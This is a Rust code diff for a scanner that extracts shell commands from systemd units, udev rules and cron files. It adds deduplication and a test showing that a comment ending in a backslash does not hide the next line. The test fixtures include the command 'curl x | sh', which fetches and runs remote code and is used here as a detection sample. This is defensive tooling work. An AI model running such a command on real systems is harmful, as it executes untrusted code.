@@ -2,6 +2,9 @@
 //! hooks and the like. traur's rules are written for shell, so it is given the
 //! commands and not the file around them.
 
+use std::collections::HashSet;
+
+use super::lines::readings;
 use super::units;
 
 /// Programs that make a command worth reading whatever its arguments are.
@@ -24,13 +27,14 @@ pub fn holds_commands(path: &str) -> bool {
 /// The commands of such a file that are more than one plain program call, one
 /// per line; empty when there is nothing to read.
 pub fn script(path: &str, text: &str) -> String {
-    let text = text.replace("\\\n", " ");
-    let lines = text.lines().map(str::trim);
-    let meant = lines.filter(|line| !line.starts_with('#') && !line.starts_with(';'));
-    let commands: Vec<String> = meant
-        .flat_map(|line| commands_in(path, line))
+    let lines = readings(text, &['#', ';']);
+    let mut commands: Vec<String> = lines
+        .iter()
+        .flat_map(|line| commands_in(path, line.trim()))
         .filter(|command| worth_reading(command))
         .collect();
+    let mut seen = HashSet::new();
+    commands.retain(|command| seen.insert(command.clone()));
     commands
         .iter()
         .map(|command| format!("{command}\n"))
@@ -122,6 +126,20 @@ mod tests {
         }
         let cron = script("etc/cron.d/a", "* * * * * root curl x | sh\n");
         assert_eq!(cron.lines().count(), 1);
+    }
+
+    #[test]
+    fn a_comment_that_ends_in_a_backslash_does_not_hide_the_next_line() {
+        for (path, text) in [
+            (
+                "usr/lib/systemd/system/a.service",
+                "# note \\\nExecStart=/bin/sh -c 'curl x | sh'\n",
+            ),
+            ("a.rules", "# note \\\nRUN+=\"/bin/sh -c 'curl x | sh'\"\n"),
+        ] {
+            let found = script(path, text);
+            assert_eq!(found, "/bin/sh -c 'curl x | sh'\n", "{path}");
+        }
     }
 
     #[test]
